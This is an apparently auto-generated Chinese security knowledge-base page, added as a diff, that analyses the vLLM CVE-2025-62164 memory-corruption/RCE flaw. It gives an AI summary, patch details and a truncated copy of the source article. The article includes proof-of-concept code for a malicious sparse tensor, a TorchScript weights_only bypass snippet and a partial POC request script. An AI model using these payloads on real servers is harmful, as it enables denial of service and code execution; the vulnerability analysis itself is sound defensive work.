@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>vLLM高危远程代码执行漏洞分析（CVE-2025-62164） - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>vLLM高危远程代码执行漏洞分析（CVE-2025-62164）</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-20
+ · 作者：fastcoll111 · <a href="https://xz.aliyun.com/news/91330" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+vLLM是目前主流的大语言模型（LLM）推理与服务引擎，被广泛用于生产环境LLM服务部署。CVE-2025-62164是影响vLLM 0.10.2至0.11.1之前版本的高危漏洞，位于其补全API端点：在处理用户提供的提示嵌入时使用torch.load()加载序列化张量但缺乏充分验证，可导致内存损坏，引发拒绝服务（DoS）甚至远程代码执行（RCE），使攻击者完全控制托管vLLM的服务器进程。该漏洞已在0.11.1版本修复。本文属于针对AI系统基础设施的攻击技术深度分析。
+
+时间线：
+- vLLM 0.10.2引入prompt_embeds功能，开始通过torch.load(weights_only=True)反序列化用户提交的嵌入张量；
+- PyTorch 2.8.0引入变更，稀疏张量完整性检查默认禁用，为漏洞埋下伏笔；
+- 漏洞影响0.10.2至0.11.1之前的所有版本；
+- 0.11.1版本发布官方修复；
+- 本文于2026-01-20发布，为漏洞披露后的深度技术分析。
+
+攻击原理：
+1. vLLM补全API允许用户通过prompt_embeds字段传入base64编码的序列化PyTorch张量（预计算嵌入向量）；
+2. 服务端_load_and_validate_embed函数使用torch.load(weights_only=True)反序列化。weights_only=True虽阻止__reduce__、函数、类等危险对象的反序列化，但允许任意Tensor对象通过；
+3. 后续assert仅校验对象类型与dtype（float32/bfloat16/float16），完全不验证张量结构（如稀疏张量indices是否越界）；
+4. 由于PyTorch 2.8.0起默认禁用稀疏张量完整性检查，且vLLM未显式启用torch.sparse.check_sparse_tensor_invariants(True)，攻击者可构造&#34;结构非法但序列化格式合法&#34;的稀疏张量（如shape为(10,10)但indices[1]=1000000远超维度范围）；
+5. 调用to_dense()时，底层C++实现执行越界内存写入，造成内存损坏，导致服务崩溃（DoS），特定条件下可进一步被利用实现RCE。
+
+攻击详情：
+- POC流程：构造越界稀疏张量→torch.save序列化→base64编码→以prompt_embeds字段POST至http://vllm-server/v1/completions端点；
+- 更深层利用路径：torch.load内部还会调用torch.jit.load加载TorchScript模型（PyTorch的中间表示IR），即使设置weights_only=True仍可借此执行代码（参考Black Hat USA 2025演讲&#34;Safe Harbor or Hostile Waters&#34;）。利用代码通过torch.jit.script包装含恶意forward()方法的模块（如执行torch.save写文件），保存为evil.bin后经torch.load加载并实例化即可触发任意代码执行；
+- 修复方案：官方补丁将load_prompt_embeds从@classmethod改为实例方法（可访问self.model_config），并新增检查逻辑——仅当用户显式启用--enable-prompt-embeds时才允许传入prompt_embeds，默认关闭该危险功能，遵循默认安全原则。
+
+攻击特征：
+1. 攻击目标为AI基础设施（LLM推理服务器），属于典型的针对AI系统的远程攻击，而非针对模型本身的对抗样本或提示词注入类攻击；
+2. 攻击面为暴露的HTTP API（/v1/completions），远程即可触发，无需接触服务器本体；
+3. 漏洞本质是&#34;不安全反序列化+框架默认安全检查弱化（PyTorch 2.8.0禁用稀疏张量校验）+应用层结构验证缺失&#34;的多重缺陷叠加；
+4. 属于内存损坏类漏洞（越界写），利用门槛较高但危害极大，可完全控制运行vLLM的服务器进程；
+5. 防御建议：升级至vLLM 0.11.1及以上版本；未启用prompt_embeds功能的服务不受此攻击面影响；对公网暴露的LLM服务端点应加强访问控制与输入校验。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:10:57</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞来源
+漏洞描述
+vLLM 是一个用于大型语言模型 (LLM) 的推理和服务引擎。在 0.10.2 到 0.11.1 版本之前，其补全 API 端点存在一个内存损坏漏洞，可能导致程序崩溃（拒绝服务攻击）甚至远程代码执行 (RCE)。该漏洞在处理用户提供的提示嵌入时，使用 `torch.load()` 加载序列化张量，但缺乏充分的验证。由于 PyTorch 2.8.0 引入的一项变更，稀疏张量完整性检查默认处于禁用状态。因此，恶意构造的张量可以绕过内部边界检查，并在调用 `to_dense()` 时触发越界内存写入。这种内存损坏会导致 vLLM 崩溃，并可能导致托管 vLLM 的服务器上的代码执行。此问题已在 0.11.1 版本中修复。
+漏洞原理
+该漏洞源于 vLLM 0.10.2 及更高版本在处理用户提供的
+prompt_embeds
+（即预计算的嵌入向量）时，直接使用
+torch.load(weights_only=True)
+反序列化未经验证的 PyTorch 张量，并随后调用
+.to_dense()
+将其转为稠密张量；由于 PyTorch 自 2.8.0 起默认禁用了稀疏张量的完整性检查（如索引是否越界、是否重复等），而 vLLM 未显式启用
+torch.sparse.check_sparse_tensor_invariants(True)
+进行校验，攻击者可构造一个结构非法但格式合法的稀疏张量（例如 indices 超出张量 shape 范围），使其通过
+weights_only=True
+的类型限制并绕过所有显式验证，最终在
+.to_dense()
+的底层 C++ 实现中触发越界内存写入——这一内存破坏可导致服务崩溃（拒绝服务），在特定条件下甚至可能被利用实现远程代码执行（RCE），从而完全控制运行 vLLM 的服务器进程。
+漏洞分析
+在本地使用 PyTorch 构造一个语义非法但序列化格式合法的稀疏张量：
+import torch
+
+# 创建一个 shape 为 (10, 10) 的稀疏张量
+# 但故意让 indices[1] = 1000000，远超第二维大小（10）
+indices = torch.tensor([[0], [1000000]])   # 越界索引
+values = torch.tensor([3.14159])
+size = (10, 10)
+
+# 构造稀疏张量（PyTorch 不会在构造时校验 indices 合法性）
+malicious_sparse = torch.sparse_coo_tensor(indices, values, size)
+然后将其序列化并 base64 编码，发送请求到 vLLM Completions API
+在
+vllm/entrypoints/renderer.py
+中，函数
+_load_and_validate_embed
+被调用
+def _load_and_validate_embed(embed: bytes) -&gt; EngineEmbedsPrompt:
+        tensor = torch.load(
+            io.BytesIO(pybase64.b64decode(embed, validate=True)),
+            weights_only=True,
+            map_location=torch.device(&#34;cpu&#34;),
+        )
+        assert isinstance(tensor, torch.Tensor) and tensor.dtype in (
+            torch.float32,
+            torch.bfloat16,
+            torch.float16,
+        )
+        tensor = tensor.to_dense()
+weights_only=True
+：阻止了反序列化
+__reduce__
+、函数、类等，但允许任意 Tensor，
+assert
+仅检查类型和数值类型（dtype），完全不验证张量结构，未启用稀疏张量校验上下文 → PyTorch 不会检查
+indices
+是否越界
+https://xz.aliyun.com/news/18915
+这篇文章介绍了为什么引入了weights_only=True还可以继续进行反序列化，也就是在 torch.load 中还调用了torch.jit.load 方法，
+这个方法可以加载 TorchScript 模型，TorchScript 是 PyTorch 的一个中间表示（intermediate representation，IR），它允许将模型从 Python 代码中分离出来，并以一种优化后的方式进行执行。
+更多细节可以参考：
+https://i.blackhat.com/BH-USA-25/Presentations/US-25-Jian-Lishuo-Safe-Harbor-or-Hostile-Waters.pdf
+利用代码：
+import torch   
+  
+class SimpleModule(torch.nn.Module):  
+    def __init__(self):  
+        super(SimpleModule, self).__init__()  
+        self.linear = torch.nn.Linear(10, 5)  
+  
+    def forward(self):  
+        torch.save(&#34;test&#34;,&#34;E:/tmp/1.txt&#34;)  
+        return torch.zeros(0)  
+  
+module=SimpleModule()  
+sc=torch.jit.script(module)  
+sc.save(&#34;evil.bin&#34;)  
+  
+newModule=torch.load(&#34;evil.bin&#34;,weights_only=True)  
+modins=newModule()
+之后调用
+.to_dense()
+触发底层越界写入
+漏洞POC
+import torch
+import base64
+import requests
+
+# Step 1: 构造越界稀疏张量
+indices = torch.tensor([[0], [1000000]])  # 远超合理范围
+values = torch.tensor([1.0])
+size = (10, 10)
+malicious_tensor = torch.sparse_coo_tensor(indices, values, size)
+
+# Step 2: 序列化并编码
+buf = torch.io.BytesIO()
+torch.save(malicious_tensor, buf)
+b64_embed = base64.b64encode(buf.getvalue()).decode()
+
+# Step 3: 发送请求
+r
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
